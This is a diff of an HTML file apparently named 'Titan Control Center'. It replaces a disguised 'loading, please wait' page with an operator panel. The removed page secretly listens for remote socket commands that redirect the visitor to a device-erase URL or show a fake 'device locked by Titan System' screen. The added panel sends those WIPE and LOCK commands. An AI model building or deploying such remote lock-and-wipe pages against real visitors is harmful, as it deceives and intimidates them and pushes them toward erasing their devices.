@@ -1,14 +1,35 @@
-<script src="/socket.io/socket.io.js"></script>
-<script>
-    const socket = io();
-    socket.on('execute', (data) => {
-        if(data.action === 'WIPE') {
-            window.location.replace("https://www.google.com/android/find?action=erase");
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Titan Control Center</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>
+        body { background: #000; color: #0f0; font-family: monospace; text-align: center; padding: 20px; }
+        .panel { border: 2px solid #0f0; padding: 20px; display: inline-block; border-radius: 10px; width: 100%; max-width: 400px; }
+        input { background: #111; color: #0f0; border: 1px solid #0f0; padding: 10px; width: 80%; margin: 10px 0; text-align: center; }
+        button { width: 85%; padding: 15px; margin: 10px 0; font-weight: bold; cursor: pointer; border-radius: 5px; }
+        .wipe { background: red; color: white; border: none; }
+        .lock { background: orange; color: black; border: none; }
+    </style>
+</head>
+<body>
+    <div class="panel">
+        <h1>TITAN COMMAND</h1>
+        <p>Status: <span id="status">Connecting...</span></p>
+        <input type="password" id="adminPass" placeholder="Enter Password">
+        <br>
+        <button class="wipe" onclick="send('WIPE')">⚠️ FULL WIPE (FORMAT)</button>
+        <button class="lock" onclick="send('LOCK')">🔒 LOCK SCREEN</button>
+    </div>
+    <script src="/socket.io/socket.io.js"></script>
+    <script>
+        const socket = io();
+        socket.on('connect', () => { document.getElementById('status').innerText = "ONLINE"; });
+        function send(action) {
+            const pass = document.getElementById('adminPass').value;
+            socket.emit('admin_command', { pass: pass, action: action });
+            alert('Action Sent: ' + action);
         }
-        if(data.action === 'LOCK') {
-            document.body.innerHTML = "<h1 style='color:red;text-align:center;margin-top:20%'>DEVICE LOCKED BY TITAN SYSTEM<br>Contact Admin to Unlock</h1>";
-            document.body.style.backgroundColor = "black";
-        }
-    });
-</script>
-<h1>جاري تحميل المحتوى... برجاء الانتظار</h1>
+    </script>
+</body>
+</html>
